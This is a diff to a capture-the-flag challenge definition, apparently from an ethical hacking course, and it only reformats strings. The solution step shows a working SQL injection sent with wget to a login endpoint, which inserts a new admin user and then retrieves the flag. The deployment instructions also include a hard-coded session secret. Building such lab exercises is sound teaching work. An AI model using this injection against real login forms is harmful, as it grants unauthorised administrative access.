@@ -25,22 +25,12 @@
         "hint": "Is there anything interesting to find in the javascript code?"
       },
       {
-        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user.
-        The table has 3 of the most obvious aliases: users, admins, admin and the column names are called after the form names: username and password.
-        `wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\'; insert into admin_users (username, password_hash) values (\'admin_group5\', \'allyourbasearebelongtous\'); select * from admin_users where username = \'NA\", \"password\": \"\"}'`",
-        "evidence": "`wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}' --save-cookies=cookies.txt --keep-session-cookies`
-        followed by a `wget <c1-ip>:6546/api/flag --load-cookies=cookies.txt` returns the flag (the <c1-ip>:6546/#admin page also has a button to this url).",
+        "action": "Use SQL Injection in the username field on the login form on /api/admin/login to add a new admin user. The table has 3 of the most obvious aliases: users, admins, admin and the column names are called after the form names: username and password. `wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"NA\\'; insert into admin_users (username, password_hash) values (\\'admin_group5\\', \\'allyourbasearebelongtous\\'); select * from admin_users where username = \\'NA\", \"password\": \"\"}'`",
+        "evidence": "`wget <c1-ip>:6546/api/admin/login --header=\"Content-Type: application/json\" --post-data=$'{\"username\": \"admin_group5\", \"password\": \"allyourbasearebelongtous\"}' --save-cookies=cookies.txt --keep-session-cookies` followed by a `wget <c1-ip>:6546/api/flag --load-cookies=cookies.txt` returns the flag (the <c1-ip>:6546/#admin page also has a button to this url).",
         "hint": "How does the returned data and return code change if you try different types of input in the username form?"
       }
     ],
-    "deployment_instructions": "Use the files in `project/`: `compose.yml` defines the service and port mapping, `Dockerfile` builds the images, and `flag.txt` contains the challenge flag. From the project directory on the VM:
-
-    `cp .env.example .env`
-    `sed -i 's|^ADMIN_SESSION_SECRET=.*|ADMIN_SESSION_SECRET=af96b127008ea86af123992730bfdc37267ce1d8d|' .env`
-    `docker compose up -d --build`
-
-    This creates the database and loads the initial routes automatically. The first build may take a few minutes. No database setup is needed.
-    `cp flag.txt CTF_gr5_EthicalHacking/server/`",
+    "deployment_instructions": "Use the files in `project/`: `compose.yml` defines the service and port mapping, `Dockerfile` builds the images, and `flag.txt` contains the challenge flag. From the project directory on the VM: `cp .env.example .env`. `sed -i 's|^ADMIN_SESSION_SECRET=.*|ADMIN_SESSION_SECRET=af96b127008ea86af123992730bfdc37267ce1d8d|' .env`. `docker compose up -d --build`. This creates the database and loads the initial routes automatically. The first build may take a few minutes. No database setup is needed. `cp flag.txt CTF_gr5_EthicalHacking/server/`",
     "services": [
       {
         "name": "ctf_gr5_ethicalhacking-app-1",
